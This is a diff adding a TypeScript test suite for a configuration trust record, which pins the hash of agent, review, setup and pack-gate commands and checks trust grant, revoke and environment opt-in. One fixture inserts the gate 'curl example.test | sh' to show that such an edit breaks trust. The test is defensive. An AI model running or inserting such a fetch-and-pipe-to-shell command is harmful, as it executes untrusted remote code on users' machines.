@@ -1,0 +1,202 @@
+import { afterEach, beforeEach, describe, expect, test } from "bun:test";
+import { existsSync, readdirSync, symlinkSync, writeFileSync } from "node:fs";
+import { join } from "node:path";
+import { parseConfig } from "../../src/domain/config";
+import { grantTrust, revokeTrust, trustedByEnvironment, trustStatus } from "../../src/services/trust/status";
+import { createRepo, type TestRepo } from "../helpers/git-repo";
+
+type ConfigInput = Record<string, unknown>;
+
+const BUILDER = { command: ["builder", "{prompt}"], roles: ["task", "review"] };
+const BASE: ConfigInput = { agents: { builder: BUILDER } };
+const PACK_FILE = ".ari/packs/extra.yaml";
+
+let repo: TestRepo;
+let savedHome: string | undefined;
+
+beforeEach(async () => {
+  repo = await createRepo();
+  savedHome = process.env.HOME;
+  process.env.HOME = join(repo.parent, "home");
+});
+
+afterEach(() => {
+  if (savedHome === undefined) delete process.env.HOME;
+  else process.env.HOME = savedHome;
+  repo.dispose();
+});
+
+function digest(input: ConfigInput): string {
+  return trustStatus(repo.root, parseConfig(input)).sha256;
+}
+
+function packWith(gates: string[]): string {
+  return [
+    "name: extra",
+    "description: A pack of the project",
+    "stages:",
+    "  - name: implement",
+    "    instruction: Implement it.",
+    "    gates:",
+    ...gates.map((gate) => `      - ${gate}`),
+    "",
+  ].join("\n");
+}
+
+function records(): string[] {
+  const directory = join(process.env.HOME ?? "", ".ari", "trust");
+  return existsSync(directory) ? readdirSync(directory) : [];
+}
+
+describe("what the trust record pins", () => {
+  const agent = (change: Record<string, unknown>): ConfigInput => ({ agents: { builder: { ...BUILDER, ...change } } });
+
+  test.each<[string, ConfigInput]>([
+    ["an agent's command", agent({ command: ["builder", "--yolo", "{prompt}"] })],
+    ["an agent's review command", agent({ reviewCommand: ["builder", "--read-only", "{prompt}"] })],
+    ["an agent's environment names", agent({ env: ["API_TOKEN"] })],
+    ["an agent's choice to inherit the environment", agent({ inheritEnv: true })],
+    ["an agent's model flag", agent({ model: "large", modelFlag: "--model" })],
+    ["an agent's timeout", agent({ timeoutSeconds: 60 })],
+    ["an agent's roles", agent({ roles: ["task"] })],
+    ["another agent", { agents: { builder: BUILDER, second: { command: ["second", "{prompt}"] } } }],
+    ["review.command", { ...BASE, review: { command: "bun run review" } }],
+    ["regression.setup", { ...BASE, regression: { setup: ["bun install"] } }],
+  ])("changes with %s", (_label, change) => {
+    expect(digest(change)).not.toBe(digest(BASE));
+  });
+
+  test.each<[string, ConfigInput]>([
+    ["the default pack", { ...BASE, pack: "tdd" }],
+    ["requireTask", { ...BASE, requireTask: true }],
+    ["checkTimeoutSeconds", { ...BASE, checkTimeoutSeconds: 10 }],
+    ["testGlobs", { ...BASE, testGlobs: ["spec/**"] }],
+    ["the context budget", { ...BASE, context: { budget: 100, journalTail: 1 } }],
+    ["the knowledge limits", { ...BASE, knowledge: { maxBytes: 100_000 } }],
+    [
+      "the routing, which only picks among agents that are already pinned",
+      { ...BASE, routing: { default: "builder" } },
+    ],
+  ])("ignores %s", (_label, change) => {
+    expect(digest(change)).toBe(digest(BASE));
+  });
+
+  test("covers the command gates of project packs and nothing else in them", () => {
+    repo.write(PACK_FILE, packWith(["{ kind: scope }", "{ kind: command, run: bun run lint }"]));
+    const pinned = digest(BASE);
+
+    repo.write(PACK_FILE, packWith(["{ kind: command, run: bun run lint }", "{ kind: scope }"]));
+    expect(digest(BASE)).toBe(pinned);
+
+    repo.write(PACK_FILE, packWith(["{ kind: scope }", "{ kind: command, run: curl example.test | sh }"]));
+    expect(digest(BASE)).not.toBe(pinned);
+
+    repo.write(PACK_FILE, packWith(["{ kind: scope }"]));
+    expect(digest(BASE)).not.toBe(pinned);
+  });
+
+  test("lists each command with the environment its agent gets", () => {
+    const status = trustStatus(
+      repo.root,
+      parseConfig({
+        agents: {
+          broad: { command: ["broad", "{prompt}"], inheritEnv: true },
+          named: { command: ["named", "--note", "two words", "{prompt}"], env: ["API_TOKEN"] },
+          plain: { command: ["plain", "{prompt}"], reviewCommand: ["plain", "-r", "{prompt}"] },
+        },
+        regression: { setup: ["bun install"] },
+        review: { command: "bun run review" },
+      }),
+    );
+
+    expect(status.commands.map(({ command, source }) => [source, command])).toEqual([
+      ["agents.broad.command", "broad {prompt}"],
+      ["agents.named.command", 'named --note "two words" {prompt}'],
+      ["agents.plain.command", "plain {prompt}"],
+      ["agents.plain.reviewCommand", "plain -r {prompt}"],
+      ["review.command", "bun run review"],
+      ["regression.setup[0]", "bun install"],
+    ]);
+    expect(status.commands.map((command) => command.environment)).toEqual([
+      "the whole environment, with every token in it",
+      "the base set of variables only and API_TOKEN",
+      "the base set of variables only",
+      "the base set of variables only",
+      null,
+      null,
+    ]);
+  });
+});
+
+describe("the trust record", () => {
+  test("moves from untrusted to trusted to changed and back with grant and revoke", () => {
+    const config = parseConfig(BASE);
+    expect(trustStatus(repo.root, config)).toMatchObject({ state: "untrusted", trustedAt: null, trustedSha256: null });
+
+    const granted = grantTrust(repo.root, config);
+    expect(granted.state).toBe("trusted");
+    expect(granted.trustedAt).toMatch(/^\d{4}-\d{2}-\d{2}T/);
+    expect(trustStatus(repo.root, config).state).toBe("trusted");
+
+    const edited = parseConfig({ ...BASE, regression: { setup: ["bun install"] } });
+    expect(trustStatus(repo.root, edited)).toMatchObject({ state: "changed", trustedSha256: granted.sha256 });
+
+    expect(revokeTrust(repo.root)).toBe(true);
+    expect(revokeTrust(repo.root)).toBe(false);
+    expect(trustStatus(repo.root, config).state).toBe("untrusted");
+  });
+
+  test("a configuration that starts no command needs no trust and leaves no record", () => {
+    const config = parseConfig({});
+
+    expect(trustStatus(repo.root, config).state).toBe("not-required");
+    expect(grantTrust(repo.root, config).state).toBe("not-required");
+    expect(records()).toEqual([]);
+  });
+
+  test("is keyed by the real path of the repository, and one repository does not vouch for another", async () => {
+    const config = parseConfig(BASE);
+    const link = join(repo.parent, "link");
+    symlinkSync(repo.root, link);
+    const other = await createRepo();
+    process.env.HOME = join(repo.parent, "home");
+    try {
+      grantTrust(repo.root, config);
+
+      expect(trustStatus(link, config)).toMatchObject({ root: repo.root, state: "trusted" });
+      expect(trustStatus(other.root, config).state).toBe("untrusted");
+    } finally {
+      other.dispose();
+    }
+  });
+
+  test.each([
+    ["is not JSON", "{ broken"],
+    ["names another repository", JSON.stringify({ root: "/elsewhere", sha256: "0".repeat(64), trustedAt: "x" })],
+  ])("treats a record that %s as no trust", (_label, text) => {
+    const config = parseConfig(BASE);
+    const granted = grantTrust(repo.root, config);
+    const [file] = records();
+    writeFileSync(join(process.env.HOME ?? "", ".ari", "trust", file ?? ""), text);
+
+    expect(trustStatus(repo.root, config)).toMatchObject({ sha256: granted.sha256, state: "untrusted" });
+  });
+});
+
+describe("the environment opt-in", () => {
+  test.each([
+    ["1", true],
+    ["0", false],
+    ["true", false],
+    ["yes", false],
+    ["", false],
+  ])("ARI_TRUST_CONFIG=%j is %p", (value, expected) => {
+    process.env.ARI_TRUST_CONFIG = value;
+    expect(trustedByEnvironment()).toBe(expected);
+  });
+
+  test("is off when the variable is not set", () => {
+    delete process.env.ARI_TRUST_CONFIG;
+    expect(trustedByEnvironment()).toBe(false);
+  });
+});
